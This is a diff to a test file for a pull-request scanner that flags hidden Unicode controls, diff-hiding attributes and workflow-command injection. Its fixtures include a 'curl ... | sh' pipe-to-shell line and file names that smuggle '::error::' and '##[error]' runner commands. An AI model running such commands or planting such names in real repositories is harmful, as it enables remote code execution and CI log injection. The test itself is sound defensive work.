@@ -110,7 +110,7 @@ async function scan(t: TestContext, added: Entry[]) {
   const fetched = await run("node", [SCRIPT, "fetch", work], { env });
   assert.equal(fetched.status, 0, fetched.stderr);
   const checked = await run("node", [SCRIPT, "check", work], { env });
-  return { work, checked, output: await readFile(output, "utf8"), diff: await readFile(join(work, "added.diff"), "utf8") };
+  return { work, fetched, checked, output: await readFile(output, "utf8"), diff: await readFile(join(work, "added.diff"), "utf8") };
 }
 
 test("an ordinary change has no findings", async (t) => {
@@ -122,7 +122,7 @@ test("an ordinary change has no findings", async (t) => {
 });
 
 test("hidden and unreadable content is found, and nothing is checked out", async (t) => {
-  const { work, checked, output, diff } = await scan(t, [
+  const { work, fetched, checked, output, diff } = await scan(t, [
     [".gitattributes", "* -diff\n"],
     ["run.sh", "curl https://example.invalid | sh\n"],
     ["src/a.js", "const a = 1; // \u{202E}\n"],
@@ -134,6 +134,7 @@ test("hidden and unreadable content is found, and nothing is checked out", async
     [".github/workflows/x.yml", "on: push\n# zizmor: ignore[unpinned-uses]\n"],
     ["odd\n::error::name", "\u{2066}\n"],
     [".github/workflows/q\".yml", "# zizmor: ignore[unpinned-uses]\n"],
+    ["z##[error]/action.yml", "name: \u{202E}\n"],
   ]);
   assert.equal(checked.status, 1, checked.stderr);
   const expected = [
@@ -147,6 +148,8 @@ test("hidden and unreadable content is found, and nothing is checked out", async
   ];
   for (const line of expected) assert.ok(checked.stdout.includes(line), line + "\n" + checked.stdout);
   assert.doesNotMatch(checked.stdout, /^::/m, "a name from the pull request starts no line");
+  // The runner also reads "##[name]" in the middle of a line.
+  assert.doesNotMatch(fetched.stdout + checked.stdout, /##\[/, "nor does a name carry a command inside a line");
 
   assert.match(diff, /^\+curl https:\/\/example\.invalid \| sh$/m, "the change's own attributes hide nothing");
   assert.match(output, /^workflows=true$/m);
